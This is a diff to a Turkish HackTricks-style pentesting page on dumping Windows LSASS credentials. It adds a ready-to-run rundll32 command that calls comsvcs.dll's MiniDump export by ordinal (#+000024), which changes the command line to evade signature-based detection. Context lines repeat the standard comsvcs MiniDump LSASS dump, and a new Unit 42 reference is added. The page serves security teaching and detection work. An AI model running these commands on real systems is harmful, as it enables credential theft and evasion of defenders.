@@ -96,6 +96,12 @@ rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump <lsass pid> lsass.dmp full
 
 **Bu süreci** [**lssasy**](https://github.com/Hackndo/lsassy) ile otomatikleştirebilirsiniz.
 
+**Çağrı sırasına dayalı çağırma:** `rundll32.exe`, `MiniDump` adını kullanmak yerine aynı `comsvcs.dll` dışa aktarımını `#+000024` olarak çağırabilir. Bildirilen durumda `tasklist` ve `find`, LSASS PID'sini belirledi. Bu, LSASS'i dökmek için gereken erişimi değil, komut satırını değiştirir. Çıktı dosyasının `.dmp` uzantısına sahip olması gerekmez.<sup>[[19]](#references)</sup>
+
+```cmd
+rundll32.exe C:\Windows\System32\comsvcs.dll,#+000024 <lsass_pid> C:\Windows\Temp\lsass.dmp full
+```
+
 ### <span class="translation-source-anchor" id="dumping-lsass-with-task-manager"></span>**Task Manager ile lsass dökümü alma**
 
 1. Görev çubuğuna sağ tıklayın ve Görev Yöneticisi'ne tıklayın
@@ -559,9 +565,6 @@ Bunun anlamı şudur: **donanıma bağlama, cihaz dışına aktarmayı engeller 
 - **Chrome bellek dökümleri** veya şüpheli işlemler arası bellek erişimi konusunda uyarı verin.
 - Tekrarlanan **Google Şifre Yöneticisi kurtarma PIN'i** istemlerini veya beklenmedik yeniden kayıt işlemlerini araştırın.
 - WebAuthn **`signCount`** değerinin senkronize edilmiş geçiş anahtarlarında genellikle işe yaramadığını ve sabit kalabileceğini unutmayın; bu nedenle klasik klon tespiti zayıftır.
-
-
-
 ## <span class="translation-source-anchor" id="references"></span>Kaynaklar
 
 - [1] [Unit 42 – Yüksek Değerli Sektörleri Hedef Alan ve Yıllarca Tespit Edilmeyen Operasyonlara İlişkin Bir Soruşturma](https://unit42.paloaltonetworks.com/cl-unk-1068-targets-critical-sectors/)
@@ -582,4 +585,4 @@ Bunun anlamı şudur: **donanıma bağlama, cihaz dışına aktarmayı engeller 
 - [16] [S12 DumpNTDS.cpp](https://github.com/S12cybersecurity/HandleRedirect/blob/main/DumpNTDS/DumpNTDS/DumpNTDS.cpp)
 - [17] [VMkatz - desteklenen girdiler ve hızlı başlangıç](https://github.com/nikaiw/VMkatz)
 - [18] [0xdf - HTB: Kontrol Noktası](https://0xdf.gitlab.io/2026/10/24/htb-checkpoint.html)
-{{#include ../../banners/hacktricks-training.md}}
+- [19] [Unit 42 – QUIC ve Covert: Güneydoğu Asya Hükümetlerini Hedef Alan Yeni HTTP/3 Destekli RAT'ler](https://unit42.paloaltonetworks.com/custom-rats-target-southeast-asia-governments)
